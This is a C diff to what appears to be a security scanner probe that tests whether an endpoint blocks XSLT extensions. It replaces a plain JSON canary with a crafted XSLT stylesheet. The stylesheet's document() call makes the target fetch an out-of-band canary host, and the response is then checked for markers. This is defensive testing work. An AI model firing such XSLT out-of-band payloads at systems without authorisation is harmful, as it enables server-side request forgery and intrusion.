@@ -68,32 +68,40 @@ static int probe_proto_013_xml_xslt_extension_block_execute(rico_probe_ctx_t *ct
     char verdict[64];
     snprintf(verdict, sizeof(verdict), "TARGET_UNREACHABLE");
 
-    char xml_buf[512];
-    size_t xml_len = 0;
+    char xslt_buf[768];
     char oast_fqdn[256];
     memset(oast_fqdn, 0, sizeof(oast_fqdn));
-    (void)rico_oast_format_token("oast.rico.local", "proto-canary", oast_fqdn, sizeof(oast_fqdn));
-    if (rico_xml_build_safe_canary(oast_fqdn, "canary", xml_buf, sizeof(xml_buf), &xml_len) == RICO_PROBE_OK && xml_len > 0) {
-        protocol_code = (int)xml_len;
+    (void)rico_oast_format_token("oast.rico.local", "proto-013-xslt", oast_fqdn, sizeof(oast_fqdn));
+    int xlen = snprintf(xslt_buf, sizeof(xslt_buf),
+                        "<?xml version=\"1.0\"?>\n"
+                        "<xsl:stylesheet version=\"1.0\" xmlns:xsl=\"http://www.w3.org/1999/XSL/Transform\">\n"
+                        "  <xsl:template match=\"/\"><out><xsl:copy-of select=\"document('https://%s/xslt')\"/></out></xsl:template>\n"
+                        "</xsl:stylesheet>",
+                        oast_fqdn);
+    if (xlen > 0 && (size_t)xlen < sizeof(xslt_buf)) {
+        protocol_code = xlen;
     }
-    rico_probe_secure_zero(xml_buf, sizeof(xml_buf));
-    rico_probe_secure_zero(oast_fqdn, sizeof(oast_fqdn));
 
-    /* HTTP/Gateway evaluation when target is an HTTP/gRPC/parser/lab responder */
-    if (strcmp(verdict, "TARGET_UNREACHABLE") == 0) {
+    /* Transmit built XSLT document() canary to transformation endpoint */
+    if (strcmp(verdict, "TARGET_UNREACHABLE") == 0 && xlen > 0 && (size_t)xlen < sizeof(xslt_buf)) {
         rico_http_session_t sess;
         if (rico_session_init(&sess, target_host, target_port, use_tls, (uint32_t)timeout_sec) == RICO_PROBE_OK) {
             rico_probe_http_response_t resp;
             memset(&resp, 0, sizeof(resp));
             int hrc = rico_session_request(&sess, "POST", target_path,
-                                           "X-Rico-Proto-Probe: proto_013\r\nContent-Type: application/json\r\n",
-                                           "{\"canary\":\"rico-proto-canary\"}", 29, &resp);
+                                           "X-Rico-Proto-Probe: proto_013\r\nContent-Type: application/xml\r\n",
+                                           xslt_buf, (size_t)xlen, &resp);
             rico_session_clear(&sess);
             if (hrc == RICO_PROBE_OK && resp.connection_success) {
                 http_status = resp.http_status;
                 if (!rico_v4_classify_fail_closed_http(http_status, false, false, verdict, sizeof(verdict))) {
+                    static const char *const k_xslt_markers[] = {
+                        "\"xslt_extension_allowed\":true",
+                        "\"xslt_document_resolved\":true"
+                    };
                     if (http_status >= 200 && http_status < 300 &&
-                        rico_v4_has_acceptance_indicator(resp.resp_buf, "\"xslt_extension_allowed\":true")) {
+                        (rico_v4_has_acceptance_indicator(resp.resp_buf, "\"xslt_extension_allowed\":true") ||
+                         rico_v4_body_contains_any(resp.resp_buf, k_xslt_markers, 2U))) {
                         snprintf(verdict, sizeof(verdict), "%s", RICO_VERDICT_CONTROL_GAP_CONFIRMED);
                         confidence_score = 0.99;
                     } else if (http_status == 400 || http_status == 401 || http_status == 403 || http_status == 405 || http_status == 407 || http_status == 415 || http_status == 425) {
@@ -108,6 +116,8 @@ static int probe_proto_013_xml_xslt_extension_block_execute(rico_probe_ctx_t *ct
             rico_probe_secure_zero(&resp, sizeof(resp));
         }
     }
+    rico_probe_secure_zero(xslt_buf, sizeof(xslt_buf));
+    rico_probe_secure_zero(oast_fqdn, sizeof(oast_fqdn));
 
     char esc_path[768];
     rico_probe_json_escape(target_path, strlen(target_path), esc_path, sizeof(esc_path));
